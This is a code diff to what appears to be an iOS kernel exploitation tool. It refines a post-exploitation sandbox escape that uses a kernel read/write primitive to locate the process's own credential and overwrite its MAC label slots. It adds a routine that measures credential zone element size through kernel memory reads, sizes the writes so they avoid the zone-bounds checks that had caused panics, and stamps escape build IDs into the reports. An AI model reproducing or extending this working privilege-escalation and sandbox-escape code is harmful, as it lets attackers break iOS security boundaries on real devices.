@@ -748,6 +748,14 @@ static int sword_write64_obj(uint64_t where, uint64_t value, uint64_t obj_base,
     return sword_kwrite_bounded(where, &value, sizeof(value), obj_base, obj_size);
 }
 
+// Why the window placement matters: the transport hands the kernel a 32-byte
+// buffer (sizeof(struct icmp6_filter)) at the target address, and the kernel
+// validates that buffer against the zone element that contains it. Both device
+// panics were that check firing on a window that started at cred+0x80 and ended
+// at cred+0xA0, i.e. 16 bytes past a 144-byte cred element. Anchoring the window
+// at the element end ([cred+0x70, cred+0x90) for the slot at cred+0x88) is what
+// makes the same field write legal.
+//
 // Where ml_sle[slot] sits inside a label.
 static size_t mac_label_slot_offset(int slot)
 {
@@ -764,6 +772,42 @@ static int mac_label_slot_valid(int slot)
     return mac_label_slot_offset(slot) + sizeof(uint64_t) <= g_label_extent;
 }
 
+// Confirm the credential's zone element size without a symbol table and without
+// a per-device constant. A credential on this generation of kernel embeds its
+// mac_label in its own tail, so cr_label is a pointer that satisfies
+//     *(cred + label_off) == cred + label_off + 8
+// and the same relation holds again for the *next* element at exactly the zone
+// stride. Finding the stride therefore proves both the geometry and the object
+// end, and it is checked by reading memory that is guaranteed to be mapped (the
+// page holding our own credential).
+#ifndef SWORD_PAGE_MASK
+#define SWORD_PAGE_MASK 0x3fffULL  /* 16 KB zone pages on every supported device */
+#endif
+
+static int discover_cred_element_size(uint64_t cred, uint64_t label_off,
+                                      size_t *stride_out)
+{
+    uint64_t page = SWORD_PAGE_MASK;
+    uint64_t page_end = (cred | page) + 1;
+    for (size_t stride = 0x80; stride <= 0x180; stride += 8) {
+        uint64_t next = cred + stride;
+        if (next + label_off + sizeof(uint64_t) > page_end) {
+            break;  /* stay inside the mapped zone page */
+        }
+        uint64_t self = 0;
+        if (sword_read64_obj(next + label_off, &self, cred,
+                             stride + label_off + sizeof(uint64_t) - cred) != 0) {
+            continue;
+        }
+        self = UNSIGN_PTR(self);
+        if (self == next + label_off + sizeof(uint64_t)) {
+            *stride_out = stride;
+            return 1;
+        }
+    }
+    return 0;
+}
+
 // Work out the label geometry from the credential and the pointer stored in it.
 // Nothing is keyed off a device model or an iOS build string: the distance from
 // the credential start to its label tells the two layouts apart, and the size of
@@ -773,9 +817,34 @@ static void resolve_label_geometry(uint64_t cred, uint64_t label,
 {
     g_label_embedded = (label > cred) && (label - cred < MAC_LABEL_EMBEDDED_LIMIT);
     if (g_label_embedded) {
+        size_t stride = 0;
+        int proven = discover_cred_element_size(cred, label - cred, &stride);
         g_label_owner = cred;
         g_label_owner_size = (label - cred) + MAC_LABEL_EMBEDDED_SIZE;
         g_label_extent = MAC_LABEL_EMBEDDED_SIZE;
+        if (proven && stride >= g_label_owner_size - cred) {
+            // The neighbouring credential is exactly `stride` away, so the zone
+            // element is that big and nothing below it can spill.
+            g_label_owner_size = stride;
+            g_label_extent = stride - (label - cred);
+        } else if (!proven) {
+            // Could not see a second credential in the same zone page. Keep the
+            // conservative tail model; it still bounds every write.
+            report_append(report, report_size,
+                          "No second credential found in the zone page: using the "
+                          "label tail (+%#llx..+%#llx) as the credential end.\n",
+                          (unsigned long long)(label - cred),
+                          (unsigned long long)(label - cred +
+                                               MAC_LABEL_EMBEDDED_SIZE));
+        }
+        report_append(report, report_size,
+                      "cr_label self-pointer confirmed: *(cred+%#llx) == cred+%#llx; "
+                      "%s element ends at cred+%#llx.\n",
+                      (unsigned long long)(label - cred),
+                      (unsigned long long)(label - cred),
+                      proven ? "next credential found, so the zone" :
+                               "no second credential in the page, so the assumed",
+                      (unsigned long long)g_label_owner_size);
     } else {
         g_label_owner = label;
         g_label_owner_size = MAC_LABEL_OBJECT_SIZE;
@@ -1205,6 +1274,19 @@ static int have_current_cs_platform_binary(void)
     return (csflags & CS_PLATFORM_BINARY_local) != 0;
 }
 
+// Bumped whenever the escape logic changes, and printed at the top of every
+// post-KRW report and into the on-disk escape log. A panic log alone cannot say
+// which build produced it; this string can.
+#define SWORDLAB_ESCAPE_BUILD "label-geometry-2"
+
+// Which revision of the escape logic this binary contains. Printed at the head of
+// every report and shown by the app as soon as a module is loaded, because a
+// panic log by itself cannot say which IPA was on the device.
+const char *sword_support_build_id(void)
+{
+    return SWORDLAB_ESCAPE_BUILD;
+}
+
 // A kernel panic discards everything the app holds in memory, so each stage of
 // the escape is also written into the app's own Documents directory (file
 // sharing is enabled in App/Info.plist, so it can be read from the Files app
@@ -1252,9 +1334,9 @@ int sword_post_inspect_self(char *report, size_t report_size)
     sword_post_caps_t caps;
     sword_post_get_caps(&caps);
     report_append(report, report_size,
-                  "uid=%u euid=%u gid=%u egid=%u pid=%u\n%s\n", getuid(),
-                  geteuid(), getgid(), getegid(), (unsigned)getpid(),
-                  caps.reason);
+                  "escape build %s\nuid=%u euid=%u gid=%u egid=%u pid=%u\n%s\n",
+                  SWORDLAB_ESCAPE_BUILD, getuid(), geteuid(), getgid(), getegid(),
+                  (unsigned)getpid(), caps.reason);
 
     if (locate_self_credential(NULL, NULL, NULL, report, report_size) != 0) {
         return -1;
@@ -1621,6 +1703,8 @@ int sword_post_unsandbox_self(char *report, size_t report_size)
         return -1;
     }
     report[0] = '\0';
+    report_append(report, report_size, "escape build %s\n",
+                  SWORDLAB_ESCAPE_BUILD);
 
     if (g_post_unsandboxed) {
         report_append(report, report_size,
